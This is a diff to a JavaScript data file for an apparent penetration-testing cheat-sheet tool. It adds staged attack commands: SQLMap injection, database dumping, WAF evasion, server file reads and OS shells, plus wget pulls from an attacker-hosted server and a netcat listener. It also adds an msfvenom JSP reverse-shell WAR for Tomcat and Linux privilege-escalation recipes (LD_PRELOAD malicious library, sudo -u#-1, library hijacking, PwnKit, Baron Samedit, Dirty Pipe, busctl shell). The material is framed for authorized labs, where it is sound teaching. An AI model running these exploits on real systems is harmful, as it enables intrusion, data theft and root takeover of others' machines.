@@ -26,6 +26,34 @@ const resources = {
   "authDefense": {
     "name": "OWASP Authentication Cheat Sheet",
     "url": "https://cheatsheetseries.owasp.org/cheatsheets/Authentication_Cheat_Sheet.html"
+  },
+  "sqlmap": {
+    "name": "SQLMap — user manual",
+    "url": "https://github.com/sqlmapproject/sqlmap/wiki/Usage"
+  },
+  "gtfobins": {
+    "name": "GTFOBins — Unix binaries for privilege escalation",
+    "url": "https://gtfobins.github.io/"
+  },
+  "hacktricksPrivesc": {
+    "name": "HackTricks — Linux Privilege Escalation",
+    "url": "https://book.hacktricks.xyz/linux-hardening/privilege-escalation"
+  },
+  "baronSamedit": {
+    "name": "CVE-2021-3156 — Sudo heap overflow (Baron Samedit)",
+    "url": "https://www.sudo.ws/security/advisories/unescape_overflow/"
+  },
+  "sudoBypass": {
+    "name": "CVE-2019-14287 — Sudo runas -1 bypass",
+    "url": "https://www.sudo.ws/security/advisories/minus_1_uid/"
+  },
+  "pwnkit": {
+    "name": "CVE-2021-4034 — pkexec (PwnKit)",
+    "url": "https://www.qualys.com/2022/01/25/cve-2021-4034/pwnkit.txt"
+  },
+  "dirtyPipe": {
+    "name": "CVE-2022-0847 — Dirty Pipe",
+    "url": "https://dirtypipe.cm4all.com/"
   }
 };
 
@@ -33,8 +61,8 @@ const stages = [
   {
     "id": "reconnaissance",
     "title": "01 — Reconnaissance",
-    "purpose": "Discover exposed ports and identify the services behind them.",
-    "when": "Start with an authorized host. Discover its ports, then identify the services on the ports you found.",
+    "purpose": "Discover live hosts, exposed ports and the services behind them.",
+    "when": "Start with an authorized scope. Find which hosts are up, then all their ports, then identify the services and versions on the ports you found.",
     "references": [
       "nmap"
     ],
@@ -43,39 +71,48 @@ const stages = [
       {
         "id": "nmap-checks",
         "title": "Nmap",
-        "purpose": "Network discovery and service identification.",
+        "purpose": "Network discovery and service identification, in order: live hosts, all ports, service versions.",
         "commands": [
+          {
+            "id": "nmap-host-discovery",
+            "title": "Discover live hosts on the subnet",
+            "code": "nmap -sn <network>/24",
+            "when": "First step on a new subnet, before scanning any single host.",
+            "description": "-sn disables port scanning and only performs host discovery (ping sweep), listing the hosts that answer so you know which targets are up. Example: nmap -sn 10.129.0.0/24."
+          },
           {
             "id": "tcp-complet",
             "title": "Discover all TCP ports",
-            "code": "nmap -p- -T4 --min-rate=2000 <local IP address>",
-            "description": "Checks all TCP ports with faster timings and a requested minimum of 2,000 packets per second."
+            "code": "nmap -p- -T4 --min-rate=2000 <target>",
+            "when": "Once you have a live host, enumerate every open TCP port before probing services.",
+            "description": "Checks all 65535 TCP ports with faster timings and a requested minimum of 2,000 packets per second."
           },
           {
             "id": "nmap-services",
             "title": "Identify services and versions",
-            "code": "nmap -sC -sV -p <port list> <local IP address>",
-            "description": "Runs the default NSE scripts and version probes against the comma-separated ports you found."
+            "code": "nmap -sC -sV -p <port list> <target>",
+            "when": "Last step: run against only the ports the full scan reported open.",
+            "description": "Runs the default NSE scripts (-sC) and version probes (-sV) against the comma-separated ports you found."
           },
           {
             "id": "nmap-version-all",
             "title": "Investigate an unidentified service",
-            "code": "nmap -sV --version-all -p <port> <local IP address>",
+            "code": "nmap -sV --version-all -p <port> <target>",
             "when": "Use when the first scan leaves a service unidentified.",
             "description": "Tries all version-detection probes on the selected port."
           },
           {
             "id": "workflow-udp",
             "title": "Check the 20 most common UDP ports",
-            "code": "sudo nmap -sU --top-ports 20 <local IP address>",
+            "code": "sudo nmap -sU --top-ports 20 <target>",
             "when": "Use when the host is expected to expose UDP services.",
             "description": "Checks the 20 UDP ports ranked most common by Nmap."
           },
           {
             "id": "nmap-no-discovery",
             "title": "Scan a known host that does not answer discovery",
-            "code": "nmap -Pn -n -sC -sV <local IP address>",
-            "when": "Use when you have confirmed the test host is online.",
+            "code": "nmap -Pn -n -sC -sV <target>",
+            "when": "Use when you have confirmed the test host is online but it does not reply to ping.",
             "description": "Skips host discovery and DNS resolution, then runs default scripts and version checks."
           }
         ]
@@ -88,7 +125,7 @@ const stages = [
           {
             "id": "nmap-os",
             "title": "Estimate the operating system",
-            "code": "sudo nmap -O --osscan-guess <local IP address>",
+            "code": "sudo nmap -O --osscan-guess <target>",
             "when": "Use when you need to compare a network fingerprint with the host inventory.",
             "description": "Reports likely OS matches."
           }
@@ -190,8 +227,119 @@ const stages = [
     ]
   },
   {
+    "id": "web-sql-injection",
+    "title": "03 — Web Exploitation (SQL Injection)",
+    "purpose": "Detect and exploit SQL injection with SQLMap, then enumerate and extract the database.",
+    "when": "Use only against web applications in your authorized scope. Workflow: point SQLMap at the injectable parameter, confirm the injection, then enumerate from databases down to rows.",
+    "references": [
+      "sqlmap"
+    ],
+    "commands": [],
+    "sections": [
+      {
+        "id": "sqlmap-detect",
+        "title": "Detection & request input",
+        "purpose": "Give SQLMap the request and let it find the injection point.",
+        "commands": [
+          {
+            "id": "sqlmap-url",
+            "title": "Test a GET parameter",
+            "code": "sqlmap -u \"http://<target>/page.php?id=1\" --batch",
+            "when": "First try when the injectable value is in the URL query string.",
+            "description": "--batch answers all prompts with the defaults, so SQLMap runs unattended. It probes the parameter and reports which injection types work."
+          },
+          {
+            "id": "sqlmap-post",
+            "title": "Test a POST parameter",
+            "code": "sqlmap -u \"http://<target>/login.php\" --data \"uid=1&name=test\" --batch",
+            "description": "--data supplies the POST body. Mark the exact parameter to test with * (uid=1*) or name it with -p uid."
+          },
+          {
+            "id": "sqlmap-request-file",
+            "title": "Replay a captured request",
+            "code": "sqlmap -r req.txt --batch",
+            "when": "Best option for complex requests: capture in Burp (Copy to file) or browser (Copy as cURL).",
+            "description": "-r loads a full raw HTTP request from a file, including headers, cookies and body, so SQLMap tests it exactly as the browser sent it. SQLMap auto-detects JSON/XML bodies."
+          },
+          {
+            "id": "sqlmap-techniques",
+            "title": "Injection types — BEUSTQ",
+            "code": "--technique=BEUSTQ",
+            "description": "The six techniques SQLMap can use (default = all). B Boolean-based blind (true/false, ~1 req per char); E Error-based (data leaks in the SQL error, fast); U UNION query-based (results appended to the page, fastest); S Stacked queries (a second statement, needs DBMS support); T Time-based blind (reads response delay, slowest); Q Inline queries. Speed order: UNION > Error > Boolean > Time."
+          }
+        ]
+      },
+      {
+        "id": "sqlmap-enumerate",
+        "title": "Database enumeration",
+        "purpose": "Descend from the current context down to table rows.",
+        "commands": [
+          {
+            "id": "sqlmap-recon",
+            "title": "Fingerprint the database context",
+            "code": "sqlmap -u \"<URL>\" --banner --current-user --current-db --is-dba",
+            "when": "Right after confirming the injection, to know the DBMS, the user and whether you have DBA rights.",
+            "description": "Returns the DBMS banner, the current user and database, and whether that user is a database administrator (opens the OS-exploitation options below)."
+          },
+          {
+            "id": "sqlmap-tables",
+            "title": "List tables of a database",
+            "code": "sqlmap -u \"<URL>\" --tables -D <db>",
+            "description": "-D selects the database. Lists its tables so you can pick a target."
+          },
+          {
+            "id": "sqlmap-dump",
+            "title": "Dump a table",
+            "code": "sqlmap -u \"<URL>\" --dump -T <table> -D <db>",
+            "description": "Extracts the rows of the chosen table. Add -C col1,col2 for specific columns, --where=\"name LIKE 'a%'\" to filter, or --start/--stop to limit rows on large tables."
+          },
+          {
+            "id": "sqlmap-schema-search",
+            "title": "Map the schema or search for a keyword",
+            "code": "sqlmap -u \"<URL>\" --schema --search -T user",
+            "description": "--schema lists every table and column across databases; --search -T <kw> / -C <kw> finds tables or columns whose name matches a keyword (e.g. user, pass). Useful to locate credentials fast."
+          },
+          {
+            "id": "sqlmap-dumpall",
+            "title": "Dump everything (user data only)",
+            "code": "sqlmap -u \"<URL>\" --dump-all --exclude-sysdbs --batch",
+            "when": "Use when you want the whole application data set without the DBMS system databases.",
+            "description": "Dumps all databases except the built-in system ones. SQLMap auto-detects password hashes and offers to crack them (31 hash types, built-in wordlist)."
+          }
+        ]
+      },
+      {
+        "id": "sqlmap-bypass-os",
+        "title": "Bypass & OS exploitation",
+        "purpose": "Get past basic protections and, with DBA rights, reach the file system.",
+        "commands": [
+          {
+            "id": "sqlmap-waf",
+            "title": "Evade a WAF / basic protections",
+            "code": "sqlmap -u \"<URL>\" --random-agent --tamper=between,randomcase --batch",
+            "description": "--random-agent hides SQLMap's default User-Agent; --tamper applies payload-rewriting scripts (list them with --list-tampers). Related: --csrf-token=\"name\" for anti-CSRF fields, --randomize=uid, --chunked."
+          },
+          {
+            "id": "sqlmap-file-read",
+            "title": "Read a server file (DBA)",
+            "code": "sqlmap -u \"<URL>\" --file-read \"/etc/passwd\" --batch",
+            "when": "Requires --is-dba to return True.",
+            "description": "Reads a file from the database server through the injection. Retrieved files land in ~/.sqlmap/output/<target>/files/."
+          },
+          {
+            "id": "sqlmap-os-shell",
+            "title": "Get an OS shell (DBA)",
+            "code": "sqlmap -u \"<URL>\" --os-shell --technique=E",
+            "when": "Requires DBA rights; error-based is the most reliable technique for this.",
+            "description": "Attempts to write a stager and open an interactive OS command shell on the database server. --file-write / --file-dest can instead drop a web shell into the web root."
+          }
+        ]
+      }
+    ]
+  },
+  {
     "id": "login-authentication",
-    "title": "03 — Authentication Testing",
+    "title": "04 — Authentication Testing",
     "purpose": "Recognize authentication mechanisms, audit signals and limitations of password testing tools.",
     "when": "Use only in isolated training labs or an explicitly approved authentication audit. Use synthetic accounts and respect lockout and request limits.",
     "references": [
@@ -269,8 +417,206 @@ const stages = [
     ]
   },
   {
+    "id": "foothold-access",
+    "title": "05 — Access & Foothold",
+    "purpose": "Move files to and from the target and catch a shell once you have code execution.",
+    "when": "After you have a way to run commands on the target (web shell, deployed app, service). Serve a file from your machine, pull it onto the target, and catch any reverse shell.",
+    "references": [
+      "gtfobins"
+    ],
+    "commands": [],
+    "sections": [
+      {
+        "id": "file-transfer-target",
+        "title": "File transfer to the target",
+        "purpose": "Host a file on your attacker box and download it on the compromised host.",
+        "commands": [
+          {
+            "id": "http-server",
+            "title": "Serve files from your attacker box",
+            "code": "python3 -m http.server 8000",
+            "when": "Run in the directory that holds the file you want to deliver (exploit, script, binary).",
+            "description": "Starts a simple HTTP server on port 8000 exposing the current directory, so the target can fetch files from http://<your-ip>:8000/<file>."
+          },
+          {
+            "id": "wget-pull",
+            "title": "Pull the file onto the target",
+            "code": "wget http://<your-ip>:8000/<file> -O /tmp/<file>",
+            "description": "Downloads the file served above into a writable directory such as /tmp. Use curl -o /tmp/<file> http://... if wget is absent. Then chmod +x /tmp/<file> for a binary."
+          }
+        ]
+      },
+      {
+        "id": "reverse-shells",
+        "title": "Reverse shells",
+        "purpose": "Generate a payload and catch the connection back.",
+        "commands": [
+          {
+            "id": "nc-listener",
+            "title": "Start a listener",
+            "code": "nc -nvlp 4444",
+            "when": "Start this before triggering any reverse shell or payload.",
+            "description": "-n no DNS, -v verbose, -l listen, -p port. Waits on port 4444 for the target to connect back. Match this port to the LPORT in your payload."
+          },
+          {
+            "id": "msfvenom-war",
+            "title": "Build a JSP reverse-shell WAR (Tomcat)",
+            "code": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=<your-ip> LPORT=4444 -f war -o shell.war",
+            "when": "Use against a Tomcat Manager where you have deploy rights.",
+            "description": "Generates a WAR containing a JSP reverse shell. Deploy it through the Tomcat Manager (/manager/html), then browse the deployed app to trigger the callback into your nc listener."
+          },
+          {
+            "id": "shell-upgrade",
+            "title": "Upgrade a dumb shell to a PTY",
+            "code": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'",
+            "when": "Right after catching a raw reverse shell, to get job control, tab-completion and a usable prompt.",
+            "description": "Spawns a pseudo-terminal. Follow with Ctrl-Z, then stty raw -echo; fg, then export TERM=xterm for a fully interactive shell."
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "privilege-escalation-linux",
+    "title": "06 — Privilege Escalation (Linux)",
+    "purpose": "Enumerate the host, find a misconfiguration or vulnerable component, and escalate to root.",
+    "when": "After getting a foothold as an unprivileged user. Enumerate first (automated + quick wins), then follow the lead you found: sudo rights, SUID, writable libraries, or a vulnerable sudo/kernel/polkit version.",
+    "references": [
+      "gtfobins",
+      "hacktricksPrivesc"
+    ],
+    "commands": [],
+    "sections": [
+      {
+        "id": "privesc-enum",
+        "title": "Enumeration",
+        "purpose": "Collect the facts that reveal the escalation path.",
+        "commands": [
+          {
+            "id": "whoami-id",
+            "title": "Know who you are",
+            "code": "id; whoami; getent group $(id -Gn | tr ' ' ',')",
+            "when": "Very first step on a new shell.",
+            "description": "id shows your UID/GID and groups; a juicy group (docker, lxd, disk, adm, sudo, wheel, shadow) is often a direct path to root. getent group resolves each group you belong to."
+          },
+          {
+            "id": "enum-script",
+            "title": "Run the auto-enumeration script",
+            "code": "chmod +x /tmp/enum_privesc.sh && /tmp/enum_privesc.sh | tee /tmp/enum.txt",
+            "when": "Transfer the project's enum_privesc.sh to the box (see Access & Foothold), then run it to collect everything below in one pass.",
+            "description": "Read-only enumeration: identity and juicy groups, OS/kernel, users with a login shell (and any second UID 0), sudo -l, SUID/SGID, capabilities, and a tree of the home directories. Full trees are written to /tmp/enum_trees/ to keep the terminal readable. LinPEAS is a heavier public alternative."
+          },
+          {
+            "id": "sudo-l",
+            "title": "List your sudo rights",
+            "code": "sudo -n -l",
+            "when": "The single most valuable check: it tells you exactly what you can run as root.",
+            "description": "-l lists allowed commands; -n fails instead of prompting for a password, so it never hangs. A NOPASSWD entry, env_keep+=LD_PRELOAD, or SETENV all open an escalation path — cross-check the allowed binary on GTFOBins."
+          },
+          {
+            "id": "find-suid",
+            "title": "Find SUID / SGID binaries",
+            "code": "find / -perm -4000 -type f 2>/dev/null; find / -perm -2000 -type f 2>/dev/null",
+            "description": "-4000 lists SUID binaries (run as the file owner, often root), -2000 lists SGID. Compare every non-standard result against GTFOBins — many common binaries offer a documented shell escape."
+          },
+          {
+            "id": "getcap",
+            "title": "List file capabilities",
+            "code": "getcap -r / 2>/dev/null",
+            "when": "Often overlooked, frequently exploitable.",
+            "description": "Lists binaries carrying Linux capabilities. cap_setuid, cap_dac_read_search, etc. can grant root-equivalent power without a SUID bit — check GTFOBins for the matching technique."
+          }
+        ]
+      },
+      {
+        "id": "privesc-sudo",
+        "title": "Sudo abuses",
+        "purpose": "Turn an allowed sudo command or a sudo misconfiguration into a root shell.",
+        "commands": [
+          {
+            "id": "ld-preload",
+            "title": "LD_PRELOAD injection",
+            "code": "sudo LD_PRELOAD=/tmp/root.so <allowed-command>",
+            "when": "When sudo -l shows env_keep+=LD_PRELOAD and you may run at least one command with sudo.",
+            "description": "sudo keeps LD_PRELOAD, so a malicious shared library is loaded into the root process before the allowed program runs. Compile it first: gcc -fPIC -shared -o /tmp/root.so root.c -nostartfiles, where root.c has a void _init() that calls unsetenv(\"LD_PRELOAD\"); setgid(0); setuid(0); system(\"/bin/bash\"). Works with any allowed command, even a harmless one."
+          },
+          {
+            "id": "sudo-runas-bypass",
+            "title": "Runas bypass — CVE-2019-14287",
+            "code": "sudo -u#-1 /bin/bash",
+            "when": "sudo < 1.8.28 and a rule like (ALL, !root) on a command that can spawn a shell.",
+            "description": "Passing UID -1 makes sudo convert it to 0 (root), defeating a !root restriction. Check the version with sudo -V | head -n1. If the allowed binary is an interactive tool (e.g. ncdu), run it via this bypass and spawn a shell from inside it."
+          },
+          {
+            "id": "sudoers-read",
+            "title": "Read the sudoers policy",
+            "code": "sudo cat /etc/sudoers | grep -v '#' | sed -r '/^\\s*$/d'",
+            "when": "When you already have enough rights to read it.",
+            "description": "Shows the effective sudo rules without comments or blank lines, revealing NOPASSWD entries, env_keep and SETENV directives to abuse."
+          }
+        ]
+      },
+      {
+        "id": "privesc-hijack",
+        "title": "Library hijacking",
+        "purpose": "Replace or shadow a library that a privileged program loads.",
+        "commands": [
+          {
+            "id": "shared-object-hijack",
+            "title": "Shared object hijacking (SUID)",
+            "code": "readelf -d <suid-binary> | grep PATH",
+            "when": "A SUID binary that loads a library from a world-writable directory. No sudo needed.",
+            "description": "ldd <binary> shows its libraries; readelf -d ... | grep PATH reveals a RUNPATH such as /development. If that directory is writable (ls -la), drop a malicious .so there with the function the binary expects (find the name by copying libc there and running it: the 'undefined symbol' error names it). Compile: gcc src.c -fPIC -shared -o /development/libshared.so, then run the SUID binary for a root shell."
+          },
+          {
+            "id": "python-hijack",
+            "title": "Python library hijacking",
+            "code": "sudo PYTHONPATH=/tmp/ /usr/bin/python3 <script.py>",
+            "when": "sudo runs a Python script as root and you can influence a module it imports.",
+            "description": "Three vectors: (1) the imported module .py is world-writable — edit the called function to add import os; os.system('/bin/bash'); (2) a directory earlier in sys.path is writable — drop a fake module of the same name there; (3) sudo shows SETENV — set PYTHONPATH to a dir holding your fake module (shown here). The fake module/function must match the imported name. The SUID bit is ignored on interpreted scripts, so you need sudo."
+          }
+        ]
+      },
+      {
+        "id": "privesc-cve",
+        "title": "Known CVEs (sudo / polkit / kernel)",
+        "purpose": "When the component version itself is vulnerable, no misconfiguration is needed.",
+        "commands": [
+          {
+            "id": "baron-samedit",
+            "title": "Baron Samedit — CVE-2021-3156",
+            "code": "sudo -V | head -n1",
+            "when": "sudo 1.8.2–1.8.31p2 or 1.9.0–1.9.5p1. No sudo rights required.",
+            "description": "Heap buffer overflow in sudo; any local user can get root. Check the version shown here and the OS (cat /etc/lsb-release), then build and run a matching PoC (e.g. blasty/CVE-2021-3156: make, then ./sudo-hax-me-a-sandwich <target-id>)."
+          },
+          {
+            "id": "pwnkit",
+            "title": "PwnKit — CVE-2021-4034",
+            "code": "gcc cve-2021-4034-poc.c -o poc && ./poc",
+            "when": "polkit / pkexec before the January 2022 patch (polkit < 0.120). No sudo rights required.",
+            "description": "Memory corruption in pkexec; works on almost every pre-patch distro. Check pkexec --version. Compile the PoC on the target (verify gcc is present) and run it for a root shell."
+          },
+          {
+            "id": "dirty-pipe",
+            "title": "Dirty Pipe — CVE-2022-0847",
+            "code": "uname -r",
+            "when": "Linux kernel 5.8 to 5.17.",
+            "description": "Lets you write into any readable file, even root-owned, without special rights. Check the kernel version shown here; if in range, compile a PoC on the target (AlexisAhmed/CVE-2022-0847-DirtyPipe-Exploits: bash compile.sh) — exploit-1 overwrites /etc/passwd, exploit-2 hijacks a chosen SUID binary. Compile on the target to avoid GLIBC mismatches."
+          },
+          {
+            "id": "busctl-privesc",
+            "title": "D-Bus / systemd via busctl",
+            "code": "sudo busctl set-property org.freedesktop.systemd1 /org/freedesktop/systemd1 org.freedesktop.systemd1.Manager LogLevel s debug --address=unixexec:path=/bin/sh",
+            "when": "When sudo -l allows running busctl as root.",
+            "description": "The --address=unixexec:path=/bin/sh option makes busctl execute /bin/sh as the privileged user instead of talking to the real bus, yielding a root shell."
+          }
+        ]
+      }
+    ]
+  },
+  {
     "id": "local-listening-services",
-    "title": "04 — Pivoting & Local Enumeration",
+    "title": "07 — Pivoting & Local Enumeration",
     "purpose": "Inspect listening sockets and service exposure on your own Linux host.",
     "when": "Use during local administration, hardening and authorized lab troubleshooting.",
     "references": [
@@ -352,7 +698,7 @@ const stages = [
   },
   {
     "id": "shell-diagnostics",
-    "title": "05 — Toolbox",
+    "title": "08 — Toolbox",
     "purpose": "Recognize common command-line mistakes and distinguish shell commands from protocol clients.",
     "commands": [],
     "sections": [
